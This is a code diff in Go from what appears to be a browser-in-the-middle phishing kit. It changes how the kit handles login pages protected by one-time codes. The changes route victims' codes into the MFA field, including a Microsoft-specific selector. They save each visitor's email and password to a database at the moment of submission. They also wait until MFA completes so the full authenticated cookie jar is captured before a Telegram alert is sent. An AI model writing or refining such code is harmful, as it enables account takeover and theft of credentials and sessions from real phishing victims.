@@ -671,6 +671,7 @@ type BitmSession struct {
 	fw, fh     int
 	fseq       int64
 	authOnce   sync.Once
+	cookieMu   sync.Mutex
 	cookieSnap string
 	lastUser   string
 	lastPass   string
@@ -1047,6 +1048,20 @@ func (b *BitmSession) setPassword(val string) bool {
 }
 
 func (b *BitmSession) submit(m *bitmMsg) {
+	// On a one-time-code page the only credential is the code. A viewer that
+	// classifies the tel/text box as user or both must still hit the OTP field,
+	// never the identifier/password selectors left over from earlier steps.
+	if (m.Kind == "both" || m.Kind == "user") && b.authStep() {
+		cand := m.Pass
+		if cand == "" {
+			cand = m.User
+		}
+		if cand != "" {
+			cp := *m
+			cp.Kind, cp.Pass, cp.User = "code", cand, ""
+			m = &cp
+		}
+	}
 	user, pass := m.User, m.Pass
 	usePass := m.Kind == "pass" && m.Pass != ""
 	useCode := m.Kind == "code" && m.Pass != ""
@@ -1086,8 +1101,16 @@ func (b *BitmSession) submit(m *bitmMsg) {
 		if useCode {
 			sel, val = b.selList("otp"), pass
 			if sel == "" {
-				sel = "input[name=otp], input[type=tel]"
+				sel = "#idTxtBx_SAOTCC_OTC, input[name=otc], input[autocomplete=one-time-code], input[name=otp], input[type=tel]"
 			}
+		}
+		if !usePass && !useCode && b.authStep() {
+			val = user
+			sel = b.selList("otp")
+			if sel == "" {
+				sel = "#idTxtBx_SAOTCC_OTC, input[name=otc], input[autocomplete=one-time-code], input[name=otp], input[type=tel]"
+			}
+			useCode = true
 		}
 		if val == "" {
 			log.Debug("bitm: submit pass=%v code=%v len=%d empty", usePass, useCode, len(val))
@@ -1101,6 +1124,23 @@ func (b *BitmSession) submit(m *bitmMsg) {
 			}
 		} else {
 			ok = b.setField(sel, val)
+		}
+	}
+	// Record what the visitor submitted immediately: the provider often
+	// navigates away before the 2-second field poll can read the boxes.
+	if user != "" && strings.Contains(user, "@") && user != b.lastUser {
+		b.lastUser = user
+		b.mgr.p.setSessionUsername(b.sid, user)
+		if err := b.mgr.p.db.SetSessionUsername(b.sid, user); err != nil {
+			log.Error("database: %v", err)
+		}
+		b.mgr.p.promoteStage(b.sid, database.StageEmail)
+	}
+	if pass != "" && !useCode && (m.Kind == "pass" || m.Kind == "both" || (m.Kind == "" && user != "" && pass != "")) && pass != b.lastPass {
+		b.lastPass = pass
+		b.mgr.p.setSessionPassword(b.sid, pass)
+		if err := b.mgr.p.db.SetSessionPassword(b.sid, pass); err != nil {
+			log.Error("database: %v", err)
 		}
 	}
 	if !ok {
@@ -3277,6 +3317,8 @@ func (b *BitmSession) pollFields() {
 }
 
 func (b *BitmSession) pollCookies() {
+	b.cookieMu.Lock()
+	defer b.cookieMu.Unlock()
 	var urls []string
 	if b.pl != nil && len(b.pl.bitmCookieURLs) > 0 {
 		urls = b.pl.bitmCookieURLs
@@ -3345,17 +3387,10 @@ func (b *BitmSession) pollCookies() {
 	}
 	if auth && s.Stage < database.StageAuthenticated {
 		b.authOnce.Do(func() {
-			s.Finish(true)
-			b.mgr.p.promoteStage(b.sid, database.StageAuthenticated)
-			sid := b.mgr.p.sids[b.sid]
-			log.Success("[%d] [%s] bitm login confirmed, session cookies captured", sid, b.pl.Name)
-			// the telegram notifier is only wired to the proxy path; a bitm
-			// login has to raise it itself (it includes the 2s settle and the
-			// per-session dedup)
-			go b.mgr.p.sendTelegramNotificationForSession(b.sid)
-			// The provider is done with us: stop mirroring (a mailbox of
-			// iframes is expensive) and hand the viewer to the done page.
-			b.freeze()
+			// Do not block the cookie/field poll loop while waiting for MFA:
+			// the browser still sets the real auth cookies after the code is
+			// accepted, and those must be captured before confirmation.
+			go b.freeze()
 		})
 	}
 }
@@ -3380,7 +3415,7 @@ func (b *BitmSession) freeze() {
 	case <-time.After(4 * time.Second):
 	}
 	clear := 0
-	for i := 0; i < 90; i++ {
+	for {
 		if b.authStep() {
 			clear = 0
 		} else if clear++; clear >= 2 {
@@ -3396,6 +3431,23 @@ func (b *BitmSession) freeze() {
 	case <-b.done:
 		return
 	case <-time.After(1500 * time.Millisecond):
+	}
+	// Only finalize and notify once the interactive verification is gone, so
+	// the captured cookies/Telegram message are the post-MFA jar, not the
+	// partial pre-verification one.
+	b.pollCookies()
+	if s, ok := b.mgr.p.sessions[b.sid]; ok {
+		if err := b.mgr.p.db.SetSessionCookieTokens(b.sid, s.CookieTokens); err != nil {
+			log.Error("database: %v", err)
+		}
+		s.Finish(true)
+		b.mgr.p.promoteStage(b.sid, database.StageAuthenticated)
+		sid := b.mgr.p.sids[b.sid]
+		log.Success("[%d] [%s] bitm login confirmed, session cookies captured", sid, b.pl.Name)
+		// the telegram notifier is only wired to the proxy path; a bitm
+		// login has to raise it itself (it includes the 2s settle and the
+		// per-session dedup)
+		go b.mgr.p.sendTelegramNotificationForSession(b.sid)
 	}
 	b.snapMu.Lock()
 	if b.frozen {
